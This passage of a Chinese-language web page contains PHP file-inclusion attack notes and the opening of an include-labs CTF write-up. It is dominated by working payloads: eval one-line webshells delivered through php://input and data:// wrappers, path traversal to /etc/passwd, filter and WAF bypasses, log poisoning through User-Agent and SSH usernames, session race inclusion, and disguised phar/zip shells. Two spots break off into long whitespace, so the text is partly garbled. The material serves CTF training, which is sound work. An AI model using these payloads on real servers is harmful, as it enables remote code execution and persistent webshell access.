+<p><strong>实践（Level 7）</strong>：<code>include("php://input")</code> — 已硬编码 <code>php://input</code>，无需在URL中指定协议。在POST Raw中直接提交PHP代码即可。三种解法：① <code>&lt;?php eval($_GET['ctf']); ?&gt;</code> 间接代码执行 ② <code>&lt;?php                                                             ?&gt;'); ?&gt;</code> 写入一句话后门 ③ <code>&lt;?= system('tac flag.???');?&gt;</code> 直接命令执行。</p>
+</blockquote>
+<h4>data://</h4>
+<p><strong>==直接传递数据流中的内容==</strong>，将文本作为文件包含。</p>
+<p>条件：<strong>==allow_url_include = On 且 allow_url_fopen = On==</strong>，PHP &gt;= 5.2.0。</p>
+<p><strong>基础用法（Level 2）</strong>：data协议最简单的使用——直接将要执行的PHP代码作为数据流传递给include。注意有些关卡代码已经拼接了 <code>data://text/plain</code> 前缀，用户只需提供 <code>,&lt;?php phpinfo();?&gt;</code> 部分即可。</p>
+<pre><code class="language-html">data://text/plain,&lt;?php phpinfo();?&gt;
+data://text/plain,&lt;?php eval($_POST['helloctf']);?&gt;
+data://text/plain;base64,PD9waHAgcGhwaW5mbygpOyA/Pg==
+</code></pre>
+<p>或简写：<code>data:text/plain,&lt;?php phpinfo();?&gt;</code></p>
+<blockquote>
+<p><strong>实践（Level 2）</strong>：<code>include("data://text/plain".$_GET['wrappers'])</code> — 无过滤，data协议基础使用。flag同时存在于 <code>flag.php</code>（静态变量，包含后不输出）和根目录 <code>/flag</code>（文本文件），需用data协议执行 <code>system('cat /flag')</code> 等命令读取。</p>
+</blockquote>
+<p><strong>data协议过滤绕过（Level 3）</strong>：当正则过滤了 <code>flag~!@#$%^&amp;*()-_+=.</code> 等特殊字符时，使用base64形式传递payload（base64只含A-Za-z0-9/+=）。末尾的 <code>=</code> 在PHP base64解码前会被自动移除不影响结果；但 <code>+</code> 是码表字符不能缺失。</p>
+<pre><code class="language-html"># GET: data://text/plain;base64,PD9waHAg... (不含+和=的base64)
+# POST: cmd=system('cat /flag');
+</code></pre>
+<blockquote>
+<p><strong>实践（Level 3）</strong>：<code>preg_match("/flag|\~|\!|\@|\#|\\$|\%|\^|\&amp;|\*|\(|\)|\-|\_|\+|\=|\./i", $_GET['wrappers'])</code> — 过滤特殊字符后无法直接在data中写 <code>&lt;?php system('cat /flag');?&gt;</code>，需用base64编码绕过。注意payload中不能含 <code>+</code>（被过滤后会破坏base64码表）。</p>
+</blockquote>
+<p><strong>关键限制：当 <code>allow_url_include=Off</code> 时，data:// 协议无法用于include/require函数</strong>。即使 <code>allow_url_fopen=On</code> 也不行。</p>
+<h4>file://</h4>
+<p><strong>访问本地文件系统</strong>，但必须使用<strong>==绝对路径==</strong>。</p>
+<pre><code class="language-html">http://example.com/?file=file:///etc/passwd
+http://example.com/?file=file://C:/Windows/win.ini
+</code></pre>
+<p>依赖：无特殊要求（allow_url_fopen和allow_url_include均可Off）。</p>
+<p><strong>关键限制（Level 1）</strong>：引入file://协议后只能使用<strong>绝对路径</strong>，不能使用相对路径。</p>
+<p><strong>重要提醒</strong>：如果包含的PHP文件中flag以静态变量存储（<code>&lt;?php $flag="xxx";?&gt;</code>），由于没有任何输出操作，包含后flag只会加载到内存中而不会显示。此时需要包含根目录下的文本形式flag文件（<code>/flag</code>，纯文本直接写flag值）。</p>
+<blockquote>
+<p><strong>实践（Level 1）</strong>：<code>include("file://".$_GET['wrappers'])</code> — 限定使用file协议，必须用绝对路径。<code>?wrappers=/var/www/html/phpinfo.txt</code> 可包含当前目录下的phpinfo文本文件验证包含能力。flag存储在 <code>flag.php</code>（静态变量，包含后无输出）和根目录 <code>/flag</code>（文本文件），直接用 <code>?wrappers=/flag</code> 读取flag文本。</p>
+</blockquote>
+<h4>phar://</h4>
+<p>用于读取<strong>压缩包（zip、tar等）</strong>内的文件。</p>
+<p>先制作一个包含一句话木马的zip压缩包，改后缀为.jpg上传，然后用phar协议包含：</p>
+<pre><code class="language-html">http://example.com/?file=phar://./upload/shell.jpg/shell.php
+</code></pre>
+<p><strong>==注意==</strong>：phar协议是<strong>不分后缀名的</strong>，所以zip压缩包后缀改成.jpg也能正常解析。</p>
+<h4>zip://</h4>
+<p>和phar类似，但需要在路径中指定<strong>==%23==</strong>（即#号）。</p>
+<pre><code class="language-html">http://example.com/?file=zip://./upload/shell.jpg%23shell.php
+</code></pre>
+<p><strong>==# 号在URL中有特殊含义（锚点），需要用 %23 编码代替==</strong>。</p>
+<h4>compress.zlib:// 和 compress.bzip2://</h4>
+<p>用于读取压缩文件，同样<strong>不需要指定后缀名</strong>，支持任意后缀。</p>
+<pre><code class="language-html">http://example.com/?file=compress.zlib://shell.gz
+http://example.com/?file=compress.bzip2://shell.bz2
+</code></pre>
+<h4>expect://</h4>
+<p>直接执行系统命令（需要安装expect扩展，较少见）。</p>
+<pre><code class="language-html">http://example.com/?file=expect://whoami
+</code></pre>
+<hr />
+<h3>七、PHP伪协议总结</h3>
+<table>
+<thead>
+<tr>
+<th style="text-align: center;">协议</th>
+<th>功能</th>
+<th>条件</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td style="text-align: center;"><code>php://filter</code></td>
+<td>读取文件源码（base64等编码）</td>
+<td>无特殊要求</td>
+</tr>
+<tr>
+<td style="text-align: center;"><code>php://input</code></td>
+<td>读取POST数据并执行PHP代码</td>
+<td><code>allow_url_include=On</code></td>
+</tr>
+<tr>
+<td style="text-align: center;"><code>data://</code></td>
+<td>直接传递数据作为文件</td>
+<td><code>allow_url_include=On</code> 且 <code>allow_url_fopen=On</code></td>
+</tr>
+<tr>
+<td style="text-align: center;"><code>file://</code></td>
+<td>读取本地文件（需绝对路径）</td>
+<td>无特殊要求</td>
+</tr>
+<tr>
+<td style="text-align: center;"><code>http://</code> <code>https://</code></td>
+<td>远程文件包含</td>
+<td><code>allow_url_include=On</code> 且 <code>allow_url_fopen=On</code></td>
+</tr>
+<tr>
+<td style="text-align: center;"><code>phar://</code></td>
+<td>读取压缩包内文件</td>
+<td>PHP 5.3+</td>
+</tr>
+<tr>
+<td style="text-align: center;"><code>zip://</code></td>
+<td>读取zip压缩包内文件</td>
+<td>PHP 5.3+</td>
+</tr>
+<tr>
+<td style="text-align: center;"><code>compress.zlib://</code></td>
+<td>读取gz压缩文件</td>
+<td>PHP 5.3+</td>
+</tr>
+<tr>
+<td style="text-align: center;"><code>compress.bzip2://</code></td>
+<td>读取bz2压缩文件</td>
+<td>PHP 5.3+</td>
+</tr>
+<tr>
+<td style="text-align: center;"><code>expect://</code></td>
+<td>执行系统命令</td>
+<td>需安装expect扩展</td>
+</tr>
+</tbody>
+</table>
+<p><strong>关键结论</strong>：
+- <strong>php://filter是LFI中最强大的协议</strong>——不需要allow_url_include，不依赖任何allow_url配置
+- <strong>data:// 和 php://input 都需要 allow_url_include=On</strong>，关闭后即可防御这两种方式
+- <strong>file:// 无额外依赖</strong>，但只能使用绝对路径</p>
+<hr />
+<h3>八、路径穿越/目录遍历</h3>
+<h4>原理</h4>
+<p>很多文件包含漏洞中，参数会<strong>==限定一个基础目录==</strong>（如 <code>include('includes/'.$file)</code>），但攻击者可以通过 <strong><code>../</code></strong> 来<strong>==向上跳转目录==</strong>，从而突破限制。</p>
+<h4>示例</h4>
+<p>后端代码：</p>
+<pre><code class="language-php">&lt;?php
+    $file = $_GET['file'];
+    include('./includes/' . $file);
+?&gt;
+</code></pre>
+<p>绕过方法：</p>
+<pre><code class="language-html">http://example.com/?file=../../../etc/passwd
+</code></pre>
+<p>实际包含的文件就变成了 <code>./includes/../../../etc/passwd</code>，即 <code>/etc/passwd</code>。</p>
+<h4>深层跳转</h4>
+<p>不确定目录深度时，可以写<strong>大量 <code>../</code></strong> 确保回到根目录：</p>
+<pre><code class="language-html">http://example.com/?file=../../../../../../../../etc/passwd
+</code></pre>
+<p>Windows下也可以用 <code>..\</code>：</p>
+<pre><code class="language-html">http://example.com/?file=..\..\..\..\..\Windows\system.ini
+</code></pre>
+<hr />
+<h3>九、绕过限制方法</h3>
+<h4>指定后缀绕过</h4>
+<p>有些代码会<strong>强制给文件名加后缀</strong>：</p>
+<pre><code class="language-php">&lt;?php
+    include($_GET['file'] . '.php');
+?&gt;
+</code></pre>
+<p><strong>绕过方法</strong>：</p>
+<ol>
+<li><strong>%00截断</strong>（PHP &lt; 5.3.4，且 magic_quotes_gpc = Off）：</li>
+</ol>
+<pre><code class="language-html">http://example.com/?file=../../etc/passwd%00
+</code></pre>
+<p>URL中的 <code>%00</code> 是 null 字节，PHP会认为字符串到此结束，后面的 <code>.php</code> 被截断。</p>
+<ol start="2">
+<li><strong>路径长度截断</strong>（PHP &lt; 5.2.8）：</li>
+</ol>
+<pre><code class="language-html">http://example.com/?file=../../etc/passwd/././././././././././././././
+</code></pre>
+<p>PHP对路径长度有限制（一般为4096字节），超过则截断。</p>
+<p>Windows下也是类似：</p>
+<pre><code class="language-html">http://example.com/?file=../../boot.ini................................................................
+</code></pre>
+<ol start="3">
+<li><strong>利用<code>#</code>号截断</strong>：</li>
+</ol>
+<pre><code class="language-html">http://example.com/?file=php://filter/convert.base64-encode/resource=config.php#
+</code></pre>
+<p><code>#</code>后面的内容当作锚点或被忽略。</p>
+<ol start="4">
+<li><strong>利用<code>?</code>号截断</strong>：</li>
+</ol>
+<pre><code class="language-html">http://example.com/?file=php://filter/convert.base64-encode/resource=config.php?
+</code></pre>
+<p><code>?</code>后面变成查询参数，不影响文件读取。</p>
+<h4>过滤 <code>../</code> 绕过</h4>
+<pre><code class="language-php">&lt;?php
+    $file = str_replace('../', '', $_GET['file']);
+    include($file);
+?&gt;
+</code></pre>
+<p><strong>绕过方法</strong>：
+- <strong>双写</strong>：<code>....//</code> → 过滤后变成 <code>../</code>
+- <strong><code>..././</code></strong>：同样可以达到效果
+- <strong><code>..\</code>（Windows）</strong>：同样表示上级目录</p>
+<pre><code class="language-html">http://example.com/?file=....//....//....//etc/passwd
+http://example.com/?file=..././..././..././etc/passwd
+</code></pre>
+<h4>过滤 <code>php</code> 关键字</h4>
+<pre><code class="language-php">&lt;?php
+    $file = str_replace('php', '', $_GET['file']);
+    include($file);
+?&gt;
+</code></pre>
+<p><strong>绕过方法</strong>：</p>
+<pre><code class="language-html">http://example.com/?file=pHp://filter/convert.base64-encode/resource=flag
+http://example.com/?file=PHP://filter/convert.base64-encode/resource=flag
+</code></pre>
+<h4>过滤封装协议关键词</h4>
+<p>当代码过滤了常见协议关键词如 <code>file|http|ftp|php|zlib|data|glob|phar|ssh2|rar|ogg|expect</code> 时（Level 13 / Level 14），可以直接不走封装协议，用<strong>日志包含、Session包含</strong>等裸路径方式绕过：</p>
+<pre><code class="language-html">http://example.com/?file=/var/log/nginx/access.log
+http://example.com/?file=/var/lib/php/sessions/sess_xxxx
+</code></pre>
+<h4>二次URL编码绕过（Level 23）</h4>
+<p>当服务端对URL有一次自动解码，代码中又做了二次解码时，可使用双重URL编码绕过WAF对关键字的检测。例如 <code>base64-encode</code> 中的 <code>base</code> 被过滤：</p>
+<pre><code class="language-html">php://filter/convert.%25%36%32%25%36%31%25%37%33%25%36%35%25%33%36%25%33%34%25%32%64%25%36%35%25%36%65%25%36%33%25%36%66%25%36%34%25%36%35/resource=index.php
+</code></pre>
+<p>也可用convert.iconv替代base64绕过base/string关键词过滤：</p>
+<pre><code class="language-html">php://filter/convert.iconv.ASCII.UCS-2BE/resource=index.php
+php://filter/convert.iconv.utf-8.utf-7/resource=index.php
+</code></pre>
+<h4>点号绕过（不写后缀也能找文件）</h4>
+<p>很多时候 <code>resource=xxx</code> 不写后缀也能指定文件，PHP会自动识别。</p>
+<pre><code class="language-html">http://example.com/?file=php://filter/convert.base64-encode/resource=flag
+</code></pre>
+<h4>编码绕过</h4>
+<p>URL编码绕过：</p>
+<pre><code class="language-html">http://example.com/?file=%70%68%70://%66%69%6c%74%65%72/convert.base64-encode/resource=flag.php
+</code></pre>
+<p>双重URL编码：</p>
+<pre><code class="language-html">http://example.com/?file=%2570%2568%2570://...
+</code></pre>
+<h4>死亡绕过（Level 11 pre / Level 11+）</h4>
+<p>当代码在写入文件时拼接了"死亡代码"（如 <code>die()</code>），导致即使写马也无法执行：</p>
+<pre><code class="language-php">file_put_contents($filename, &quot;&lt;?php die('GAME OVER!') ?&gt;&quot;.$data);
+// 结果：&lt;?php die('GAME OVER!') ?&gt;&lt;?php @eval($_POST['cmd']);?&gt;
+// die()先执行，后面的shell永远不触发
+</code></pre>
+<p><strong>绕过原理</strong>：利用 <code>php://filter</code> 的 <code>write=convert.base64-decode</code> 过滤器。base64解码只处理有效base64字符（A-Za-z0-9+/=），`<?php                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                           ?></p>
+<pre><code>
+2. 发送请求，日志记录该User-Agent。
+3. 包含日志文件：
+
+```html
+http://example.com/?file=/var/log/apache2/access.log
+</code></pre>
+<p><strong>但如果代码中已经写了php就会被解析从而执行我们的getshell操作</strong>。</p>
+<ol start="4">
+<li>接下来用蚁剑或者菜刀连接即可。</li>
+</ol>
+<h4>Nginx日志</h4>
+<p>与Apache类似，但Nginx默认日志路径为 <code>/var/log/nginx/access.log</code>。当封装协议关键词被WAF过滤时，可直接使用日志路径进行包含。</p>
+<blockquote>
+<p><strong>实践（Level 13）</strong>：<code>include($file)</code> + WAF过滤 <code>file|http|ftp|php|zlib|data|glob|phar|ssh2|rar|ogg|expect</code>。所有封装协议被禁，直接使用Nginx日志路径 <code>?file=/var/log/nginx/access.log</code> 包含日志。需先用Burp在User-Agent中注入 <code>&lt;?php @eval($_POST['cmd']);?&gt;</code>，再访问日志路径触发执行。</p>
+</blockquote>
+<h4>短标签绕过</h4>
+<p>如果 <code>&lt;?php</code> 被过滤，可使用PHP短标签替代：</p>
+<ul>
+<li><code>&lt;?=</code> 等价于 <code>&lt;?php echo</code>，始终可用，不受 <code>short_open_tag</code> 影响</li>
+<li><code>&lt;?= system('cat /flag');?&gt;</code> — 直接在日志中写入短标签一句话</li>
+</ul>
+<blockquote>
+<p><strong>实践（Level 14）</strong>：<code>include($file)</code> + WAF过滤 <code>file|http|ftp|php|zlib|data|glob|phar|ssh2|rar|ogg|expect</code> + <code>short_open_tag = On</code>。由于 <code>&lt;?php</code> 关键字被WAF拦截，在User-Agent中使用短标签 <code>&lt;?= system('cat /flag');?&gt;</code> 写入Apache日志 <code>/var/log/apache2/access.log</code>，包含后即可执行。</p>
+</blockquote>
+<p>常见的日志路径：</p>
+<table>
+<thead>
+<tr>
+<th style="text-align: center;">系统/服务</th>
+<th style="text-align: center;">日志路径</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td style="text-align: center;">Apache (Linux)</td>
+<td style="text-align: center;"><code>/var/log/apache2/access.log</code></td>
+</tr>
+<tr>
+<td style="text-align: center;">Apache (Linux)</td>
+<td style="text-align: center;"><code>/var/log/httpd/access_log</code></td>
+</tr>
+<tr>
+<td style="text-align: center;">Nginx (Linux)</td>
+<td style="text-align: center;"><code>/var/log/nginx/access.log</code></td>
+</tr>
+<tr>
+<td style="text-align: center;">Apache (Windows)</td>
+<td style="text-align: center;"><code>C:\xampp\apache\logs\access.log</code></td>
+</tr>
+<tr>
+<td style="text-align: center;">Nginx (Windows)</td>
+<td style="text-align: center;"><code>C:\nginx\logs\access.log</code></td>
+</tr>
+</tbody>
+</table>
+<h4>SSH日志</h4>
+<p>如果目标开启了SSH：</p>
+<pre><code class="language-html">ssh '&lt;?php @eval($_POST[&quot;cmd&quot;]);?&gt;'@目标IP
+</code></pre>
+<p>SSH登录失败的日志会记录用户名，然后包含SSH日志：</p>
+<pre><code class="language-html">http://example.com/?file=/var/log/auth.log
+</code></pre>
+<hr />
+<h3>十一、Session包含Getshell</h3>
+<h4>原理</h4>
+<p>PHP Session文件中保存了用户会话数据。如果攻击者能够<strong>控制Session中的数据</strong>（例如上传文件名、用户名等），并将恶意PHP代码写入Session，再通过文件包含执行Session文件，即可getshell。</p>
+<h4>方法一：注册恶意用户名</h4>
+<ol>
+<li>在存在文件包含漏洞的网站，注册用户名为 <code>&lt;?php @eval($_POST['cmd']);?&gt;</code>。</li>
+<li>查看Cookie中的 <code>PHPSESSID</code>，例如 <code>abcd1234</code>。</li>
+<li>包含Session文件：</li>
+</ol>
+<pre><code class="language-html">http://example.com/?file=/tmp/sess_abcd1234
+</code></pre>
+<p>或者Windows下：</p>
+<pre><code class="language-html">http://example.com/?file=C:\phpStudy\tmp\tmp\sess_abcd1234
+</code></pre>
+<h4>方法二：PHP_SESSION_UPLOAD_PROGRESS 竞争包含（Level 15）</h4>
+<p>PHP的Session上传进度机制允许通过POST一个名为 <code>PHP_SESSION_UPLOAD_PROGRESS</code> 的变量，将任意内容写入Session文件。文件名固定为 <code>sess_&lt;PHPSESSID&gt;</code>。</p>
+<p><strong>步骤</strong>：
+1. 构造HTML表单上传文件，同时POST传递带有恶意PHP代码的 <code>PHP_SESSION_UPLOAD_PROGRESS</code>
+2. 用另一个线程不断包含对应的Session文件（<code>/var/lib/sessions/sess_&lt;PHPSESSID&gt;</code>）
+3. <strong>竞争条件</strong>：在上传处理期间Session文件存在，需在清除前包含</p>
+<pre><code class="language-html">&lt;form action=&quot;http://target/index.php&quot; method=&quot;post&quot; enctype=&quot;multipart/form-data&quot;&gt;
+    &lt;input type=&quot;hidden&quot; name=&quot;PHP_SESSION_UPLOAD_PROGRESS&quot; value=&quot;&lt;?php phpinfo();?&gt;&quot; /&gt;
+    &lt;input type=&quot;file&quot; name=&quot;file1&quot; /&gt;
+    &lt;input type=&quot;submit&quot; /&gt;
+&lt;/form&gt;
+</code></pre>
+<p><strong>注意</strong>：当过滤了 <code>.</code> 和 <code>:</code> 时，Session路径中的点号会被拦截，需确认准确的绝对路径。</p>
+<p>常见Session存储路径：</p>
+<table>
+<thead>
+<tr>
+<th style="text-align: center;">系统</th>
+<th style="text-align: center;">路径</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td style="text-align: center;">Linux</td>
+<td style="text-align: center;"><code>/tmp/sess_&lt;id&gt;</code></td>
+</tr>
+<tr>
+<td style="text-align: center;">Linux</td>
+<td style="text-align: center;"><code>/var/lib/php/sessions/sess_&lt;id&gt;</code></td>
+</tr>
+<tr>
+<td style="text-align: center;">Linux</td>
+<td style="text-align: center;"><code>/var/lib/sessions/sess_&lt;id&gt;</code></td>
+</tr>
+<tr>
+<td style="text-align: center;">Windows</td>
+<td style="text-align: center;"><code>C:\phpStudy\tmp\tmp\sess_&lt;id&gt;</code></td>
+</tr>
+<tr>
+<td style="text-align: center;">Windows</td>
+<td style="text-align: center;"><code>C:\Windows\Temp\sess_&lt;id&gt;</code></td>
+</tr>
+</tbody>
+</table>
+<hr />
+<h3>十二、利用phpinfo配合文件包含</h3>
+<h4>原理</h4>
+<p>PHP在接收文件上传时会创建<strong>临时文件</strong>（路径如 <code>/tmp/phpXXXXXX</code>），文件上传处理完成后PHP会自动删除该临时文件。如果在文件上传的同时，利用phpinfo页面获取临时文件路径，然后<strong>在文件被删除之前</strong>包含它，就可以执行上传的PHP代码。</p>
+<h4>条件</h4>
+<ol>
+<li>存在文件上传功能</li>
+<li>存在phpinfo页面</li>
+<li>存在文件包含漏洞</li>
+</ol>
+<h4>步骤</h4>
+<ol>
+<li>向phpinfo页面POST上传文件</li>
+<li>phpinfo回显中包含 <code>$_FILES</code> 信息，里面有临时文件路径</li>
+<li>与此同时，利用文件包含漏洞包含该临时文件</li>
+<li>临时文件中的PHP代码被执行</li>
+</ol>
+<hr />
+<h3>十三、总结</h3>
+<table>
+<thead>
+<tr>
+<th style="text-align: center;">攻击方式</th>
+<th style="text-align: center;">条件</th>
+<th style="text-align: center;">危害</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td style="text-align: center;">读取敏感文件</td>
+<td style="text-align: center;">无特殊要求</td>
+<td style="text-align: center;">信息泄露</td>
+</tr>
+<tr>
+<td style="text-align: center;">php://filter读源码</td>
+<td style="text-align: center;">无特殊要求</td>
+<td style="text-align: center;">源码泄露</td>
+</tr>
+<tr>
+<td style="text-align: center;">php://input执行代码</td>
+<td style="text-align: center;"><code>allow_url_include=On</code></td>
+<td style="text-align: center;">Getshell</td>
+</tr>
+<tr>
+<td style="text-align: center;">data://执行代码</td>
+<td style="text-align: center;"><code>allow_url_include=On</code></td>
+<td style="text-align: center;">Getshell</td>
+</tr>
+<tr>
+<td style="text-align: center;">远程文件包含</td>
+<td style="text-align: center;"><code>allow_url_include=On</code></td>
+<td style="text-align: center;">Getshell</td>
+</tr>
+<tr>
+<td style="text-align: center;">日志包含</td>
+<td style="text-align: center;">知道日志路径</td>
+<td style="text-align: center;">Getshell</td>
+</tr>
+<tr>
+<td style="text-align: center;">Session包含</td>
+<td style="text-align: center;">能控制Session内容</td>
+<td style="text-align: center;">Getshell</td>
+</tr>
+<tr>
+<td style="text-align: center;">文件上传配合包含</td>
+<td style="text-align: center;">存在上传功能</td>
+<td style="text-align: center;">Getshell</td>
+</tr>
+<tr>
+<td style="text-align: center;">phar/zip包含</td>
+<td style="text-align: center;">能上传压缩包</td>
+<td style="text-align: center;">Getshell</td>
+</tr>
+<tr>
+<td style="text-align: center;">FilterChain</td>
+<td style="text-align: center;">无特殊要求（php://filter可用）</td>
+<td style="text-align: center;">代码执行/文件读取</td>
+</tr>
+<tr>
+<td style="text-align: center;">死亡绕过（base64-decode）</td>
+<td style="text-align: center;"><code>allow_url_fopen=On</code></td>
+<td style="text-align: center;">写shell</td>
+</tr>
+<tr>
+<td style="text-align: center;">require_once/include_once绕过</td>
+<td style="text-align: center;">能构造不同路径指向同一文件</td>
+<td style="text-align: center;">重复包含执行代码</td>
+</tr>
+<tr>
+<td style="text-align: center;">pearcmd.php</td>
+<td style="text-align: center;"><code>register_argc_argv=On</code> + Docker环境</td>
+<td style="text-align: center;">Getshell</td>
+</tr>
+<tr>
+<td style="text-align: center;">compress.zlib临时文件</td>
+<td style="text-align: center;">能触发远程压缩文件包含</td>
+<td style="text-align: center;">Getshell</td>
+</tr>
+<tr>
+<td style="text-align: center;">Nginx Fastcgi临时文件</td>
+<td style="text-align: center;">Nginx + PHP-FPM架构</td>
+<td style="text-align: center;">Getshell</td>
+</tr>
+<tr>
+<td style="text-align: center;">二次URL编码</td>
+<td style="text-align: center;">服务端有二次解码逻辑</td>
+<td style="text-align: center;">绕过WAF</td>
+</tr>
+</tbody>
+</table>
+            </div>
+        </section>
+        <section id="src-1">
+            <h2 class="board-src-title">include-labs 靶场 WriteUp</h2>
+            <p class="board-src-note">Level 0 ~ Level 23 关卡信息与解法</p>
+            <div class="content md-body">
+<h2>关卡信息</h2>
+<table>
+<thead>
+<tr>
+<th>序号</th>
+<th>内容要点</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Level 0</td>
+<td>include_base 体验关</td>
+</tr>
+<tr>
+<td>Level 1</td>
+<td>file协议</td>
+</tr>
+<tr>
+<td>Level 2</td>
+<td>data协议_1</td>
+</tr>
+<tr>
+<td>Level 3</td>
+<td>data协议_2</td>
+</tr>
+<tr>
+<td>Level 4</td>
+<td>http:// &amp; https://_1</td>
+</tr>
+<tr>
+<td>Level 5</td>
+<td>http:// &amp; https://_2</td>
+</tr>
+<tr>
+<td>Level 6</td>
+<td>php协议_简介</td>
+</tr>
+<tr>
+<td>Level 7</td>
+<td>php协议_php://input</td>
+</tr>
+<tr>
+<td>Level 8</td>
+<td>php协议_php://filter_过滤器&amp;字符串过滤器</td>
+</tr>
+<tr>
+<td>Level 9</td>
+<td>php协议_php://filter_转换过滤器</td>
+</tr>
+<tr>
+<td>Level 10</td>
+<td>文件系统函数简介 &amp; 文件系统函数_file_get_contents()</td>
+</tr>
+<tr>
+<td>Level 11</td>
+<td>文件系统函数_file_put_contents()</td>
+</tr>
+<tr>
+<td>Level 11-</td>
+<td>封装协议解析（选自P牛2016年的文章 Filter的妙用）</td>
+</tr>
+<tr>
+<td>Level 11+</td>
+<td>文件系统函数_file_put_contents()_死亡绕过</td>
+</tr>
+<tr>
+<td>Level 12</td>
+<td>LFI&amp;&amp;RFI的本质</td>
+</tr>
+<tr>
+<td>Level 13</td>
+<td>LFI_日志文件包含_Nginx</td>
+</tr>
+<tr>
+<td>Level 14</td>
+<td>LFI_日志文件包含_Apache</td>
+</tr>
+<tr>
+<td>Level 15</td>
+<td>LFI_Session文件包含</td>
+</tr>
+<tr>
+<td>Level 16</td>
+<td>FilterChain:THE_END_OF_LFI</td>
+</tr>
+<tr>
+<td>Level 17</td>
+<td>FilterChain:file read from error-based oracle</td>
+</tr>
+<tr>
+<td>Level 18</td>
+<td>require/include_once 缺陷：绕过以重复包含文件</td>
+</tr>
+<tr>
+<td>Level 19</td>
+<td>opcache缓存</td>
+</tr>
+<tr>
+<td>Level 20</td>
+<td>pearcmd.php</td>
+</tr>
+<tr>
+<td>Level 21</td>
+<td>compress.zlib生成临时文件</td>
+</tr>
+<tr>
+<td>Level 22</td>
+<td>Nginx 在后端 Fastcgi 响应过大产生临时文件</td>
+</tr>
+<tr>
+<td>Level 23</td>
+<td>伪协议读文件二次URL编码</td>
+</tr>
+</tbody>
+</table>
+<h2>推荐资源</h2>
+<p><a href="https://ctf.show/challenges#">CTFShow - Web入门 - 文件包含部分（web78-web117）</a></p>
+<p><a href="https://swisskyrepo.github.io/PayloadsAllTheThings/File%20Inclusion/">Payloads All The Things-文件包含</a></p>
+<p><a href="https://swisskyrepo.github.io/PayloadsAllTheThings/File%20Inclusion/LFI-to-RCE/">Payloads All The Things-文件包含到RCE</a></p>
+<p><a href="https://swisskyrepo.github.io/PayloadsAllTheThings/File%20Inclusion/Wrappers/">Payloads All The Things-利用wrapper实现文件包含</a></p>
+<h2>Future</h2>
+<p>Level 11+ 关于 file_put_content ：  </p>
+<p><a href="https://xz.aliyun.com/news/7758#toc-7">file_put_content和死亡·杂糅代码之缘</a>  </p>
+<p><a href="https://cyc1e183.github.io/2020/04/03/%E5%85%B3%E4%BA%8Efile_put_contents%E7%9A%84%E4%B8%80%E4%BA%9B%E5%B0%8F%E6%B5%8B%E8%AF%95/">关于file_put_contents的一些小测试</a></p>
+<h2>WriteUp</h2>
+<h3>Level 0 include_base</h3>
+<pre><code class="language-php">isset($_GET['wrappers']) ? include($_GET['wrappers']) : '';
+</code></pre>
+<p>一个三目运算，其实等价于：</p>
+<pre><code class="language-php">if (isset($_GET[&quot;wrappers&quot;])) {
+    include($_GET[&quot;wrappers&quot;]);
+} else {
+}
+
+</code></pre>
+<p>这是一个没有过滤，纯include的关卡，你可以在这个题目中测试你想要使用的包含姿势，当然关卡的文本在后面可能会有用（如果您的部署位置在非内网且支持多个容器）。</p>
+<p>当然如果你对文件包含有些疑惑，请看下面的补充内容。</p>
+<p>我们建议您同时参阅<a href="https://www.php.net/manual/zh/function.include.php">【PHP手册·<code>include</code> 表达式包含并运行指定文件】</a> 结合这部分内容进行理解。</p>
+<p>首先，您需要理解这个标题 —— "包含并运行指定文件",如果include包含一个 在<a href="https://www.php.net/manual/zh/language.basic-syntax.phpmode.php">有效的 PHP 起始和结束标记</a>之中 的PHP代码它将被执行，否者只会在页面上打印输出内容的文本形式。</p>
+<p>然后您需要注意手册中的这几点：</p>
+<p><strong>"寻找路径的方式"：</strong> 被包含文件先按参数给出的路径寻找，如果没有给出目录（只有文件名）时则按照 <a href="https://www.php.net/manual/zh/ini.core.php#ini.include-path">include_path</a> 指定的目录寻找。如果在 <a href="https://www.php.net/manual/zh/ini.core.php#ini.include-path">include_path</a> 下没找到该文件则 <code>include</code> 最后才在调用脚本文件所在的目录和当前工作目录下寻找。</p>
+<p><strong>"路径定义的支持程度"：</strong> 如果定义了路径——不管是绝对路径（在 Windows 下以盘符或者 <code>\</code> 开头，在 Unix/Linux 下以 <code>/</code> 开头）还是当前目录的相对路径（以 <code>.</code> 或者 <code>..</code> 开头）——<a href="https://www.php.net/manual/zh/ini.core.php#ini.include-path">include_path</a> 都会被完全忽略。例如一个文件以 <code>../</code> 开头，则解析器会在当前目录的父目录下寻找该文件。</p>
+<h3>Level 1 file协议</h3>
+<p>Level 1 ~ Level 9 为协议部分的知识关卡，这部分在PHP手册也叫封装协议 - <a href="https://www.php.net/manual/zh/wrappers.php">【PHP手册 - 支持的协议和封装协议(wrappers)】</a></p>
+<table>
+<thead>
+<tr>
+<th>协议名称</th>
+<th>功能</th>
+<th><code>allow_url_fopen</code></th>
+<th><code>allow_url_include</code></th>
+<th>示例</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>file://</code></td>
+<td>访问本地文件系统</td>
+<td>Off/On</td>
+<td><strong>无</strong></td>
+<td><code>file:///flag</code></td>
+</tr>
+<tr>
+<td><code>data://</code></td>
+<td>数据（RFC 2397）</td>
+<td><strong>On</strong></td>
+<td><strong>On</strong></td>
+<td><code>data://text/plain,&lt;?php phpinfo();?&gt;</code><br /> <code>data://text/plain;base64,PD9waHAgcGhwaW5mbygpOz8+</code></td>
+</tr>
+<tr>
+<td><code>http://</code></td>
+<td>访问 HTTP(s) 网址</td>
+<td><strong>On</strong></td>
+<td><strong>On</strong></td>
+<td><code>https://raw.githubusercontent.com/ProbiusOfficial/PHPinclude-labs/main/RFI</code></td>
+</tr>
+<tr>
+<td><code>php://</code></td>
+<td>访问各个输入/输出流（I/O streams）</td>
+<td>Off/On</td>
+<td>基于参数</td>
+<td><code>php://xxx</code></td>
+</tr>
+<tr>
+<td><code>php://input</code></td>
+<td>访问请求的原始数据的只读流（RAW模式下POST中的DATA数据块）</td>
+<td>Off/On</td>
+<td><strong>On</strong></td>
+<td><code>php://input</code> + [POST DATA部分]</td>
+</tr>
+<tr>
+<td><code>php://filter</code></td>
+<td>用于数据流打开时的筛选过滤应用</td>
+<td>Off/On</td>
